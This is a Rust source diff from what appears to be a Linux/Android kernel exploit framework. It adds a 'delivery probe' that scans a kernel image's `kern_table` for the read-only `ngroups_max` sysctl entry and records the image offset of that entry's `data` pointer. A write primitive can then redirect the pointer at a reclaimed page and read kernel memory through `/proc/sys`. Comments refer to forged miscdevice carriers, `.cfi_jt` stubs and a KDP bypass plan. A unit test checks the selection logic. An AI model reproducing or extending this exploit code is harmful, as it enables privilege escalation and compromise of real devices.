@@ -72,7 +72,33 @@ pub struct UhmFacts {
     /// needs for the text `work.func`). Required: without it the stage cannot
     /// store a text pointer and the whole block is withheld.
     pub carrier: UhmCarrier,
+    /// The delivery probe's read channel (docs/analysis/kdp-delivery-oracle-plan.md).
+    /// Required: the stage must prove the reclaimed page before the insert.
+    pub delivery: UhmDelivery,
 }
+
+/// The delivery probe's channel: a read-only `proc_dointvec` sysctl entry
+/// whose `data` pointer the stage redirects at the candidate page. The read
+/// then returns one inline 32-bit word from the page, and no kernel pointer
+/// is taken from it (the probe's fail-safe property).
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct UhmDelivery {
+    /// Image offset of `&kern_table[i].data` — the value write's target.
+    pub entry_data: u64,
+    /// Image offset of `ngroups_max` — the pointer the entry is left at (the
+    /// W1 scratch redirect happens at runtime; this is the validated symbol).
+    pub value: u64,
+}
+
+/// The probe entry's validated shape. `/proc/sys/kernel/ngroups_max` is
+/// `{ data = &ngroups_max, maxlen = 4, mode = 0444, handler = proc_dointvec }`;
+/// a table that does not match every predicate yields no delivery block, which
+/// disables the stage (fail closed).
+const DELIVERY_NAME: &str = "ngroups_max";
+const DELIVERY_MAXLEN: u32 = 4;
+const DELIVERY_MODE: u16 = 0o444;
+/// The 5.10 `struct ctl_table` (no BTF): size, data, maxlen, mode, handler.
+const CTL_TABLE_5_10: (u64, u64, u64, u64, u64) = (0x40, 0x8, 0x10, 0x14, 0x20);
 
 /// The forged miscdevice/simple_attr carrier's per-image facts. Symbols are
 /// image offsets in the image's own pointer form (the `.cfi_jt` stub when the
@@ -202,6 +228,98 @@ fn carrier_facts(
         file_operations,
         layout_source,
     })
+}
+
+fn read_u64(kernel: &[u8], at: usize) -> Option<u64> {
+    let bytes = kernel.get(at..at.checked_add(8)?)?;
+    Some(u64::from_le_bytes(bytes.try_into().ok()?))
+}
+
+fn read_u32(kernel: &[u8], at: usize) -> Option<u32> {
+    let bytes = kernel.get(at..at.checked_add(4)?)?;
+    Some(u32::from_le_bytes(bytes.try_into().ok()?))
+}
+
+fn read_u16(kernel: &[u8], at: usize) -> Option<u16> {
+    let bytes = kernel.get(at..at.checked_add(2)?)?;
+    Some(u16::from_le_bytes(bytes.try_into().ok()?))
+}
+
+fn read_cstr(kernel: &[u8], at: usize) -> Option<&str> {
+    let rest = kernel.get(at..)?;
+    let end = rest.iter().position(|byte| *byte == 0)?;
+    std::str::from_utf8(&rest[..end]).ok()
+}
+
+/// Derive the delivery probe's sysctl entry. The `kern_table` walk uses the
+/// image's BTF layout when present and the measured 5.10 layout otherwise (the
+/// diting's own table validates with it). Every predicate must match; the
+/// caller withholds the whole `umh` block otherwise.
+fn delivery_facts(
+    kernel: &[u8],
+    base: u64,
+    symbols: &BTreeMap<String, BTreeSet<u64>>,
+    btf: Option<&Btf>,
+) -> Option<UhmDelivery> {
+    const CTL_TABLE_MAX: usize = 256;
+    let table_va = kallsyms::unique(symbols, "kern_table")?;
+    let value_va = kallsyms::unique(symbols, "ngroups_max")?;
+    let value = value_va.checked_sub(base)?;
+    let (stride, data_off, maxlen_off, mode_off, handler_off) = match btf {
+        Some(btf) => (
+            u64::from(btf.size("ctl_table")?),
+            u64::from(field(btf, "ctl_table", "data")?),
+            u64::from(field(btf, "ctl_table", "maxlen")?),
+            u64::from(field(btf, "ctl_table", "mode")?),
+            u64::from(field(btf, "ctl_table", "proc_handler")?),
+        ),
+        None => CTL_TABLE_5_10,
+    };
+    let stride = usize::try_from(stride).ok()?;
+    if !(0x20..=0x100).contains(&stride) {
+        return None;
+    }
+    let handler_is_dointvec = |offset: u64| {
+        ["proc_dointvec", "proc_dointvec.cfi_jt"]
+            .iter()
+            .filter_map(|name| kallsyms::unique(symbols, name))
+            .filter_map(|va| va.checked_sub(base))
+            .any(|candidate| candidate == offset)
+    };
+    let table = usize::try_from(table_va.checked_sub(base)?).ok()?;
+    for index in 0..CTL_TABLE_MAX {
+        let entry = table.checked_add(index.checked_mul(stride)?)?;
+        let entry_end = entry.checked_add(stride)?;
+        if entry_end > kernel.len() {
+            return None;
+        }
+        let procname = read_u64(kernel, entry)?;
+        if procname == 0 {
+            /* The zero entry terminates the table; nothing after it is part of
+             * it, so a miss up to here is a genuine failure. */
+            return None;
+        }
+        let data = read_u64(kernel, entry.checked_add(data_off as usize)?)?;
+        let maxlen = read_u32(kernel, entry.checked_add(maxlen_off as usize)?)?;
+        let mode = read_u16(kernel, entry.checked_add(mode_off as usize)?)?;
+        let handler = read_u64(kernel, entry.checked_add(handler_off as usize)?)?;
+        let name_at = usize::try_from(procname.checked_sub(base)?).ok()?;
+        if data.checked_sub(base) != Some(value) || maxlen != DELIVERY_MAXLEN || mode != DELIVERY_MODE
+        {
+            continue;
+        }
+        if read_cstr(kernel, name_at)? != DELIVERY_NAME {
+            continue;
+        }
+        if !handler_is_dointvec(handler.checked_sub(base)?) {
+            continue;
+        }
+        return Some(UhmDelivery {
+            entry_data: u64::try_from(entry.checked_add(data_off as usize)?).ok()?,
+            value,
+        });
+    }
+    None
 }
 
 /// A fixed layout for an image whose BTF is absent. The 5.10 shape is
@@ -379,6 +497,10 @@ pub fn derive(
      * through the page-free route (plan §9), and a profile without the carrier
      * facts must keep the stage disabled. */
     let carrier = carrier_facts(base, symbols, btf)?;
+    /* The delivery probe is required too: without a validated read channel the
+     * stage cannot prove the page before the insert and would run the unsafe
+     * shape (docs/analysis/kdp-delivery-oracle-plan.md §5.3). */
+    let delivery = delivery_facts(kernel, base, symbols, btf)?;
 
     Some(UhmFacts {
         text_base_delta: (base as i64).wrapping_sub(KIMAGE_TEXT_BASE as i64),
@@ -390,12 +512,57 @@ pub fn derive(
         layout_source,
         hosts,
         carrier,
+        delivery,
     })
 }
 
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn the_delivery_entry_is_validated_and_selected() {
+        use std::collections::{BTreeMap, BTreeSet};
+
+        let base = KIMAGE_TEXT_BASE;
+        let (table_off, value_off, name_off, handler_off) = (0x1000usize, 0x2000usize, 0x3000usize, 0x4000usize);
+        let mut kernel = vec![0u8; 0x6000];
+        kernel[name_off..name_off + 12].copy_from_slice(b"ngroups_max\0");
+        let put = |kernel: &mut [u8], at: usize, bytes: &[u8]| {
+            kernel[at..at + bytes.len()].copy_from_slice(bytes)
+        };
+        let entry = table_off;
+        put(&mut kernel, entry, &(base + name_off as u64).to_le_bytes());
+        put(&mut kernel, entry + 8, &(base + value_off as u64).to_le_bytes());
+        put(&mut kernel, entry + 0x10, &4u32.to_le_bytes());
+        put(&mut kernel, entry + 0x14, &0o444u16.to_le_bytes());
+        put(&mut kernel, entry + 0x20, &(base + handler_off as u64).to_le_bytes());
+        let mut symbols: BTreeMap<String, BTreeSet<u64>> = BTreeMap::new();
+        for (name, offset) in [
+            ("kern_table", table_off),
+            ("ngroups_max", value_off),
+            ("proc_dointvec", handler_off),
+        ] {
+            symbols.insert(name.to_string(), BTreeSet::from([base + offset as u64]));
+        }
+        let delivery = delivery_facts(&kernel, base, &symbols, None).expect("entry");
+        assert_eq!(
+            delivery,
+            UhmDelivery {
+                entry_data: (entry + 8) as u64,
+                value: value_off as u64,
+            }
+        );
+
+        /* A writable entry (0644) is not the channel the probe needs. */
+        put(&mut kernel, entry + 0x14, &0o644u16.to_le_bytes());
+        assert!(delivery_facts(&kernel, base, &symbols, None).is_none());
+        put(&mut kernel, entry + 0x14, &0o444u16.to_le_bytes());
+
+        /* A handler that is not proc_dointvec is refused, not guessed. */
+        put(&mut kernel, entry + 0x20, &(base + 0x5000).to_le_bytes());
+        assert!(delivery_facts(&kernel, base, &symbols, None).is_none());
+    }
 
     #[test]
     fn the_delta_is_signed_and_exact() {
